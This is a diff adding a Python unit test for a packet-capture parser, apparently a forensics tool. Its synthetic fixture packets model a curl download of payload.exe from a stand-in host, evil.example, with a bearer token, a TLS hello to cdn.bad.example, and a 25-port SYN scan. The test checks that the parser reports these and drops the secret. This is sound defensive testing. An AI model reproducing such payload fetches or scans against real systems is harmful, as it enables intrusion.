@@ -202,3 +202,34 @@ class ExtFs(unittest.TestCase):
             XF.parse(b"\0" * 4096)
         with self.assertRaises(ValueError):
             XF.parse(b"\0" * 100)
+
+
+def pcap_eth(proto, src, dst, l4):
+    ip = struct.pack(">BBHHHBBH4s4s", 0x45, 0, 20 + len(l4), 1, 0, 64, proto, 0, socket.inet_aton(src), socket.inet_aton(dst))
+    return b"\0" * 12 + b"\x08\x00" + ip + l4
+
+
+class PcapRicher(unittest.TestCase):
+    """FIXTURE: synthetic packets built here (ground truth chosen in the test)."""
+
+    def _pkts(self):
+        def tcp(src, dst, sport, dport, flags, payload=b""):
+            return pcap_eth(6, src, dst, struct.pack(">HHIIBBHHH", sport, dport, 0, 0, 0x50, flags, 1000, 0, 0) + payload)
+        hello = bytearray()
+        sni = b"cdn.bad.example"
+        ext = struct.pack(">HH", 0, len(sni) + 5) + struct.pack(">HBH", len(sni) + 3, 0, len(sni)) + sni
+        body = b"\x03\x03" + b"\x00" * 32 + b"\x00" + struct.pack(">H", 2) + b"\x13\x01" + b"\x01\x00" + struct.pack(">H", len(ext)) + ext
+        hs = b"\x01" + len(body).to_bytes(3, "big") + body
+        hello = b"\x16\x03\x01" + struct.pack(">H", len(hs)) + hs
+        pk = [(1.0, tcp("10.0.0.9", "10.0.0.1", 40000, 80, 0x18, b"GET /dl/payload.exe?token=SECRET HTTP/1.1\r\nHost: evil.example\r\nUser-Agent: curl/8\r\nAuthorization: Bearer SECRET\r\n\r\n")),
+              (2.0, tcp("10.0.0.9", "10.0.0.1", 40001, 443, 0x18, hello))]
+        pk += [(3.0 + i * 0.01, tcp("198.51.100.4", "10.0.0.1", 50000, 1000 + i, 0x02)) for i in range(25)]
+        pk += [(5.0, tcp("198.51.100.4", "10.0.0.1", 50000, 80, 0x12))]                      # SYN+ACK is not a scan probe
+        return pk
+
+    def test_http_tls_and_scan_ground_truth_and_secret_handling(self):
+        d = PC.parse(pcap_of(self._pkts()))
+        self.assertEqual([(h["method"], h["host"], h["path"], h["user_agent"], h["had_query"]) for h in d["http"]], [("GET", "evil.example", "/dl/payload.exe", "curl/8", True)])
+        self.assertNotIn("SECRET", str(d))                                                    # query string dropped, Authorization never read
+        self.assertEqual([(t["sni"], t["version"]) for t in d["tls"]], [("cdn.bad.example", "TLS1.2")])
+        self.assertEqual([(s["src"], s["dst"], s["distinct_ports"]) for s in d["syn_scan"]], [("198.51.100.4", "10.0.0.1", 25)])
